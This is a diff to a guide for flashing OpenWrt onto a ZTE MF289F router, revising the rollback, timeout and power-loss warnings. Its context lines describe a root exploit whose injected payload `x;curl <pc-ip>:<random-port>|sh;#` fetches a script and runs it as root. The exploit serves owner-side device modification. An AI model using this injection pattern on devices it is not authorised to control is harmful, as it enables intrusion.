@@ -91,7 +91,7 @@ Both `mf289f-flasher` and [scripts/mf289f_root.py](../scripts/mf289f_root.py) im
 4. The actual payload is `x;curl <pc-ip>:<random-port>|sh;#`. The semicolon runs curl after the failed dd, and `#` comments out the appended `count=1`. Requests are exactly 2049 bytes and responses exactly 1025 bytes. The implementation checks the response opcode, status, and the 80-byte command-buffer limit.
 5. The downloaded temporary script runs the requested command as root and returns combined output with a random exit-status trailer over a short-lived HTTP listener. Binary size, MD5, and SHA-256 are checked. The listener closes afterward, and nothing is installed persistently on the router.
 
-For Stage 1, the same root transport invokes the normal relay wrapper. It downloads the verified script and image into /tmp, checks both MD5 values again, and runs the flash script with output redirected to a local RAM log. A network or output-pipe failure therefore cannot interrupt the actual UBI write or rollback.
+For Stage 1, the same root transport invokes the normal relay wrapper. It downloads the verified script and image into /tmp, checks both MD5 values again, and runs the flash script with output redirected to a local RAM log. If the outer connection drops, the flasher waits for the separate completion report. Without a verified result, keep power connected and check the router state before proceeding.
 
 ### Steps for updating only ubi0_0 with RAM rollback
 
@@ -126,14 +126,16 @@ For Stage 1, the same root transport invokes the normal relay wrapper. It downlo
    ./scripts/mf289f_root.py --timeout 300 \
      'sh /tmp/router_stage1_initramfs.sh --profile mf289f --execute --md5 <EXPECTED_MD5> /tmp/openwrt-initramfs.itb > /tmp/stage1.log 2>&1; rc=$?; cat /tmp/stage1.log; exit $rc'
    ```
-   The script backs up stock ubi0_0 into `/tmp/stock_kernel_backup.bin`, resizes ubi0_0 to fit initramfs at roughly 60 LEBs, writes via ubiupdatevol with up to 3 attempts, and verifies `upd_marker=0`, `corrupted=0`, exact read-back MD5, unchanged `ubi_rootfs`, and final sync. If resize/write verification fails, it restores `/tmp/stock_kernel_backup.bin` and the original kernel LEB allocation automatically before any reboot.
+   The script backs up stock ubi0_0 into `/tmp/stock_kernel_backup.bin`, resizes ubi0_0 to fit initramfs at roughly 60 LEBs, writes via ubiupdatevol with up to 3 attempts, and verifies `upd_marker=0`, `corrupted=0`, exact read-back MD5, unchanged `ubi_rootfs`, and final sync. If resize or write verification fails, the script attempts to restore the original kernel allocation first, then the saved bytes. Check the rollback result before doing anything else.
+
+   Each execution consumes the web preflight. The script refuses to overwrite an existing RAM backup, even after rollback. Preserve it and check the last result. Never restart Stage 1 just because the connection dropped.
 5. Only after seeing "STAGE1_VERIFIED_OK", reboot manually:
    ```bash
    # Via mf289f_root.py (or run `sync && reboot` directly in an open root shell):
    ./scripts/mf289f_root.py 'sync && { (sleep 1; reboot) </dev/null >/dev/null 2>&1 & } && echo REBOOT_SCHEDULED'
    ```
 
-Wait 60 to 90 seconds after reboot. Power and Network LEDs will stay solid while the Wi-Fi LED stays off. That is normal for official initramfs.
+Allow several minutes for the router to become reachable after reboot. Power and Network LEDs will stay solid while the Wi-Fi LED stays off. That is normal for official initramfs.
 
 ## 5. Stage 2: permanent OpenWrt flash over LAN Ethernet
 
@@ -192,7 +194,7 @@ Wait 60 to 90 seconds after reboot. Power and Network LEDs will stay solid while
    On OpenWrt (both 24.10 and 25.12), a successful handoff to procd can print `Commencing upgrade. Closing all shell sessions.` and then return an ubus connection failure (often exit 10 or 246) or a signal termination (`SIGTERM`/`SIGKILL`, exit 143/137) because procd replaces itself with the upgrade process and closes running shells before replying. Once the exact handoff marker appears after a successful `sysupgrade -T`, treat that as installation in progress, not as a synchronous failure or a reason to interrupt power.
 
 > [!CAUTION]
-> Do not unplug power while sysupgrade is running. Without a 3.3 V UART adapter, interrupting NAND flashing will leave the router unbootable. Wait 60 to 90 seconds until the router reboots automatically.
+> Do not unplug power while sysupgrade is running. Without a 3.3 V UART adapter, interrupting NAND flashing will leave the router unbootable. Allow several minutes for the automatic reboot and SSH startup. A timeout leaves the installation status unconfirmed. Keep power connected and verify the running system before considering another attempt.
 
 ## 6. Verify permanent installation
 
